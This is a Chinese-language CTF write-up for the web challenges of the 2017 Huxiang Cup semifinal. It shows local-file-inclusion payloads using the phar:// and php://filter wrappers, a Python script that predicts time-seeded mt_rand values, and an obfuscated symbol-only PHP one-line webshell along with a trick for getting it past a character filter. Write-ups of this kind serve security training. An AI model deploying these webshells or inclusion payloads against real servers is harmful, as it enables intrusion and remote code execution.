@@ -1,0 +1,238 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>2017年湖湘杯复赛WriteUp【WEB部分、含源码】</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>2017年湖湘杯复赛WriteUp【WEB部分、含源码】</h1>
+
+<div class="meta">
+
+作者：AdminTony
+
+<br>
+
+发布时间：2017-11-26 14:49:37
+
+<br>
+
+浏览：8963
+
+&nbsp;&nbsp;
+
+评论：10
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">2017年湖湘杯复赛WriteUp【WEB部分、含源码】</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-11-26 14:49:37</span>
+<span class="meta_comments"><a href="articles-42790.html#comments">10</a></span>
+                        <span class="meta_author"><a href="members-profile-7752.html" title="AdminTony" rel="author" class="article-meta-data"><i class="fa fa-user"></i>AdminTony</a></span>
+                        <span class="meta_eyes">8963</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font size="6"><strong>1.WEB200：</strong></font><br>
+<br>
+题目提示：只是一个普通的上传。<br>
+<br>
+打开页面以后得到两点提示：a.只能上传png&nbsp;&nbsp;b.htmlentities(ucfirst($op)); op变量做过简单的处理。<br>
+b.打开upload页面发现<a href="https://www.t00ls.com/" target="_blank">http://118.190.87.135:10080/?op=upload</a>&nbsp;&nbsp;==&gt;&nbsp;&nbsp;op=upload应该是文件包含。<br>
+<br>
+扫描一下目录：upload.php、home.php、flag.php、show.php加上两个目录image和uploads<br>
+包含一下flag.php看看，应该不会这么简单：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/171126143686e5fec2073ea95c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/171126143686e5fec2073ea95c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+不行，那就上传一个png：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711261436e4880eacb9a30baa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711261436e4880eacb9a30baa.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+页面返回URL:&nbsp;&nbsp;op=show&amp;imagekey=cf32f1071d5f2a4b89c72df04a1b5de02dce2bf1<br>
+到这里就更加印证了是一个文件包含漏洞了，这个imagekey应该就是上传后的文件名，上传的文件应该是在uploads文件下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/171126143745d1d7c11c39a76f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/171126143745d1d7c11c39a76f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+果然，接下来要包含它。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/17112614378edfb578d78dc96f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/17112614378edfb578d78dc96f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+重新思考了一下，包含upload.php的时候，是op=upload 那么其代码应该是op=$_GET[op].’.php’;在文件中加上php的，这时候我想到phar://协议。<br>
+<br>
+将x.php(一句话shell)压缩成zip格式，然后再改成png格式上传到服务器，用包含结合phar协议来执行php文件：<br>
+Payload：<div id="code1"><pre><code>op=phar://./uploads/e3b413b087bd7f56d3a67d3f970a88c489b60e66.png/x</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/17112614385e45a48835b89c7c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/17112614385e45a48835b89c7c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+Ok，可以执行，接下来就是读取flag.php中的内容了。<br>
+Payload：x=highlight_file(‘././flag.php’);<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711261438a6b4dad041e088d7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711261438a6b4dad041e088d7.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+其实后来比赛完以后和别人交流，他们直接用包含就拿到了flag，没上传文件，用了filter协议，当时没想到。<br>
+payload：?op=php://filter/read=convert.base64-encode/resource=flag<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711261439f4964faf593fe5e3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711261439f4964faf593fe5e3.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="6"><strong>2.Web150 random</strong></font><br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 这道题是相当的坑，11点出了以后到4点左右才正常。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 像这样的题，进去没什么提示，首先想到的源代码泄露，然后审计代码绕过一些的。访问.index.php.swp存在，这个是vi编辑器留下的，但是在11点-4点之间这段时间，这个里面根本没有源码，和index一样是乱码。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/17112614404b0d0291e76cbc00.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/17112614404b0d0291e76cbc00.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;源码看到以后，就发现是mt_rand()伪加密，mt_srand()以time()为种子进行播种，mt_rand()生成的内容是依赖于time()的。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;思路：用python直接访问页面拿到pwd的值，在time()生成的时间戳变化之前提交上去，就可以绕过第一层if($pwd == $_GET[pwd])，但是这乱码是什么东东？<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;把源码放在本地，然后去生成、输出pwd 和 session。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711261441176ef2eb25d39c2d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711261441176ef2eb25d39c2d.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 发现还是乱码，那可能pwd就是乱码，ok。写个脚本，让脚本先访问题目地址，处理题目地址返回页面，取出pwd的值，再访问本地页面对比pwd的值，如果相同，则把本地页面生成的pwd、session的值分别作为pwd参数和action参数的值提交上去。还有一点就是$_SESSION[‘userLogin’]=create_password(32).rand(); 这里还有个rand()这个rand在页面中没给他播种，这里rand()还是随机的。这里我的处理是用while循环一直跑，总会有本地rand()和环境rand()的种子一样的时候，这时候就可以过第二层循环了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/17112614418429f99ccacc5531.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/17112614418429f99ccacc5531.png" class="size-full visible animated" width="480px"></a></div><br>
+额，一次就成功了。这么神。再测试：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711261441e2acbc4a2a3331e6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711261441e2acbc4a2a3331e6.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;赛后分析原因，在第一次请求页面的时候，$_SESSION[‘userLogin’]还没被赋值，不需要提交login就可以绕过这个循环，但是我是提交了这个值的，那一次成功可能真的是我运气好吧。<br>
+<br>
+附上python脚本和php本地页面<div id="code0"><pre><code class="py">Python：<br>
+<br>
+import requests,re<br>
+#re_pass = re.compile(r'&lt;br&gt;.+||')<br>
+url = "http://114.215.138.89:10080/"<br>
+while True:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; res = requests.get(url)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; s = res.content[29:-8]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print s<br>
+&nbsp; &nbsp; &nbsp; &nbsp; resloaction = requests.get("http://127.0.0.1/test.php")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; list = resloaction.content.split(' ')<br>
+params={}<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if list[0]==s :<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; params['login']=list[1]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; params['pwd']=s<br>
+&nbsp; &nbsp; &nbsp; &nbsp; #params['login']=s<br>
+&nbsp; &nbsp; &nbsp; &nbsp; resp = requests.get(url,params=params)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if 'flag' in resp.content :<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print resp.content<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; break;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; elif 'Wrong' in resp.content :<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print 'Wrong'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; elif 'first' in resp.content :<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print 'first'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else :pass</code></pre></div><div id="code2"><pre><code>&lt;?php<br>
+function create_password($pw_length =&nbsp;&nbsp;10){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $randpwd = "";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for ($i = 0; $i &lt; $pw_length; $i++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $randpwd .= chr(mt_rand(100, 200));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $randpwd;<br>
+}<br>
+mt_srand(time());<br>
+$pwd=create_password();<br>
+echo $pwd.' ';&nbsp; &nbsp; <br>
+//echo "&lt;br&gt;";<br>
+echo create_password(32).rand();</code></pre></div>3.WEB300<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711261443f337640d646930e5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711261443f337640d646930e5.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;访问看到源码，过滤了很多字符，但是()[]=’+.;这些字符没过滤，题目又提示能getshell。这让我想起了以前在网上看到过的一个符号一句话木马。<br>
+找了很久终于找到了符号一句话<div id="code3"><pre><code>&lt;?php<br>
+$_=[].[];$__='';$_=$_[''];$_=++$_;$_=++$_;$_=++$_;$_=++$_;$__.=$_;<br>
+$_=++$_;$_=++$_;$__=$_.$__;$_=++$_;$_=++$_;$_=++$_;$_=++$_;$_=++$_;<br>
+$_=++$_;$_=++$_;$_=++$_;$_=++$_;$_=++$_;$_=++$_;$_=++$_;$_=++$_;$__.=$_;${'_'.$__}[_](${'_'.$__}[__]);<br>
+?&gt;</code></pre></div>但是提交却被拦截。后来测试了一下发现在url中的+表示空格。那么需要给+进行一下URL编码，这样在提交以后默认做一次URL解码，+就回来了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711261445c9edafbcfcc8de06.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711261445c9edafbcfcc8de06.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/171126144502bf341016dc1b66.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/171126144502bf341016dc1b66.png" class="size-full visible animated" width="480px"></a></div> <br>
+WEB400没做出来，比赛环境关闭之前7分钟改了题。也是没谁了。<br>
+<strong><font size="6">4.题目源码及其他wp</font></strong><br>
+其他题目是队友做的，我只负责WEB，这里把我们汇总后的writeup也放上来。以及题目源码。<br>
+<br>
+writeup：链接：<a href="https://pan.baidu.com/s/1dFLFhfz" target="_blank">http://pan.baidu.com/s/1dFLFhfz</a> 密码：fh9e<br>
+WEB源码：链接：<a href="https://pan.baidu.com/s/1dFnjh5J" target="_blank">http://pan.baidu.com/s/1dFnjh5J</a> 密码：zmeq<br>
+<br>
+TCV=0</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/77/52_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7752.html"><span>AdminTony</span></a><span class="posts">65篇文章</span><span class="posts">1095篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
